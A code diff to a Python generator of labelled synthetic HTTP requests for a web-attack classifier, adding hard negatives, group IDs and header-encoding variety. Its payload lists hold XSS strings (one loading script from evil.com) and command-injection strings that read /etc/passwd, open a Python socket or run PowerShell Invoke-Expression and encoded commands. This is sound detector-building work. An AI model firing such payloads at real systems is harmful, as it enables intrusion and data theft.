@@ -21,6 +21,7 @@ Run:
 """
 import argparse
 import csv
+import hashlib
 import json
 import os
 import random
@@ -78,6 +79,9 @@ HARD_NEGATIVES = [
     "id verification process",
     "order by date asc",
     "group by category",
+    "powershell deployment guide",
+    "invoke-webrequest reference documentation",
+    "invoke-expression syntax tutorial",
 ]
 
 PATH_TEMPLATES = [
@@ -159,6 +163,9 @@ XSS_PAYLOADS = [
     "\"><img src=1 onerror=alert(1)>",
     "';alert(String.fromCharCode(88,83,83))//",
     "<script/src=//evil.com/xss.js>",
+    '<svg:script>confirm(3)</svg:script>',
+    '<xhtml:script>prompt(2)</xhtml:script>',
+    '<html:script>confirm(4)</html:script>',
 ]
 
 CMDI_PAYLOADS = [
@@ -182,6 +189,12 @@ CMDI_PAYLOADS = [
     "; python3 -c 'import socket,subprocess;s=socket.socket()'",
     "127.0.0.1\ncat /etc/passwd",
     "%0acat%20/etc/passwd",
+    'powershell.exe -NoProfile -Command Get-Process',
+    'powershell -EncodedCommand VwByAGkAdABlAA==',
+    'Invoke-Expression -Command Get-Service',
+    'Invoke-WebRequest -Uri https://example.org/info',
+    'powershell.exe -Command Get-Date',
+    'Invoke-Expression -Command Get-Location',
 ]
 
 ATTACK_CLASSES = {
@@ -215,6 +228,10 @@ def rand_path() -> str:
     tpl = rng.choice(PATH_TEMPLATES)
     return tpl.format(id=rand_id(), cat=rng.choice(CATEGORIES),
                       year=rand_year(), slug=rand_slug())
+
+
+def group_hash(kind: str, value: str) -> str:
+    return kind + ':' + hashlib.sha256(value.encode('utf-8')).hexdigest()
 
 
 def rand_query_params(n: int = None) -> Dict[str, str]:
@@ -284,18 +301,21 @@ def rand_body(method: str) -> str:
 # ── Generators ────────────────────────────────────────────────────────────────
 def make_benign_row(use_hard_neg: bool = False) -> Dict:
     method = rng.choice(METHODS)
-    path = rand_path()
+    template = rng.choice(PATH_TEMPLATES)
+    path = template.format(id=rand_id(), cat=rng.choice(CATEGORIES), year=rand_year(), slug=rand_slug())
     params = rand_query_params()
 
     if use_hard_neg:
         # Inject hard-negative text into a param
         key = rng.choice(list(params.keys()) or ['q'])
-        params[key] = rng.choice(HARD_NEGATIVES)
+        hard_negative = rng.choice(HARD_NEGATIVES)
+        params[key] = hard_negative
 
     url = build_url(path, params)
     headers = rand_headers(method)
     body = rand_body(method)
-    return {'method': method, 'url': url, 'headers': json.dumps(headers), 'body': body, 'label': 'benign'}
+    group = group_hash('benign-hard', hard_negative) if use_hard_neg else group_hash('benign-template', template)
+    return {'method': method, 'url': url, 'headers': json.dumps(headers), 'body': body, 'label': 'benign', 'group_id': group}
 
 
 def make_attack_row(label: str, payloads: List[str]) -> Dict:
@@ -307,7 +327,9 @@ def make_attack_row(label: str, payloads: List[str]) -> Dict:
     # Distribute payloads across injection points
     inject_into = rng.choice(['query', 'body', 'header'])
 
-    if inject_into == 'query' or method in ('GET', 'DELETE'):
+    if inject_into == 'body' and method not in ('POST', 'PUT'):
+        inject_into = 'query'
+    if inject_into == 'query':
         params[rng.choice(['q', 'id', 'search', 'input'])] = payload
         url = build_url(path, params)
         body = rand_body(method) if method in ('POST', 'PUT') else ''
@@ -320,15 +342,17 @@ def make_attack_row(label: str, payloads: List[str]) -> Dict:
         body = json.dumps(body_dict)
         headers = rand_headers(method)
     else:
-        params[rng.choice(['q', 'id', 'search', 'input'])] = payload
         url = build_url(path, params)
         body = rand_body(method) if method in ('POST', 'PUT') else ''
         headers = rand_headers(method)
-        # Also put payload in User-Agent for variety
-        if rng.random() < 0.2:
+        if rng.random() < 0.5:
+            from urllib.parse import quote
+            headers['user-agent'] = quote(payload, safe='')
+        else:
             headers['user-agent'] = payload
 
-    return {'method': method, 'url': url, 'headers': json.dumps(headers), 'body': body, 'label': label}
+    return {'method': method, 'url': url, 'headers': json.dumps(headers), 'body': body, 'label': label,
+            'group_id': group_hash(label, payload)}
 
 
 # ── Main ──────────────────────────────────────────────────────────────────────
@@ -338,6 +362,8 @@ def main():
     parser.add_argument('--seed', type=int, default=SEED)
     parser.add_argument('--out', default=os.path.join(os.path.dirname(__file__), 'dataset.csv'))
     args = parser.parse_args()
+    if args.rows < MIN_PER_CLASS * len(ATTACK_CLASSES) + 3:
+        parser.error('row count is too small for all classes')
 
     rng.seed(args.seed)
 
@@ -359,8 +385,8 @@ def main():
 
     rng.shuffle(rows)
 
-    fieldnames = ['method', 'url', 'headers', 'body', 'label']
-    with open(args.out, 'w', newline='', encoding='utf-8') as f:
+    fieldnames = ['method', 'url', 'headers', 'body', 'label', 'group_id']
+    with open(args.out, 'x', newline='', encoding='utf-8') as f:
         writer = csv.DictWriter(f, fieldnames=fieldnames)
         writer.writeheader()
         writer.writerows(rows)
